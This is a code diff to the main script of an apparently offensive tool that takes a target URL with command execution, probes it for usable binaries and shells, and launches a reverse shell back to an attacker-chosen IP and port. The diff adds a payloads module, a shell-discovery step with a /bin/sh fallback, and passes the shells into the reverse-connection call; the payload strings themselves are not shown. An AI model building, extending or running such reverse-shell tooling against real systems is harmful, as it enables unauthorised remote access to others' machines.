@@ -4,6 +4,7 @@ import subprocess
 
 import psutil
 
+from data import payloads
 from modules import commands, connection, flags, local, logger
 
 parser = argparse.ArgumentParser(
@@ -12,7 +13,7 @@ parser = argparse.ArgumentParser(
 )
 parser = flags.setup(parser)
 results = parser.parse_args()
-flags.splash()
+logger.splash()
 if not results.force:
     logger.log("Verifying commands can be executed...")
     if not commands.verify(results.url, results.verbose):
@@ -41,9 +42,14 @@ else:
     port = results.port
 logger.log(f"Final connection string will be {ip}:{port}...")
 logger.log("Finding bins...")
-bins = commands.find_bins(results.url, results.verbose)
+bins = commands.find_bins(results.url, results.verbose, list(payloads.bins.keys()), results.only)
+logger.log("Finding shells...")
+shells = commands.find_bins(results.url, results.verbose, payloads.shells)
 if len(bins) < 1:
     logger.log("No valid bins found.")
     quit()
+if len(shells) < 1:
+    logger.log("No valid shells found. Defaulting to /bin/sh")
+    shells = ["/bin/sh"]
 logger.log("Executing reverse shell...")
-commands.reverse_connection(bins, results.url, ip, port, results.verbose)
+commands.reverse_connection(bins, shells, results.url, ip, port, results.verbose)
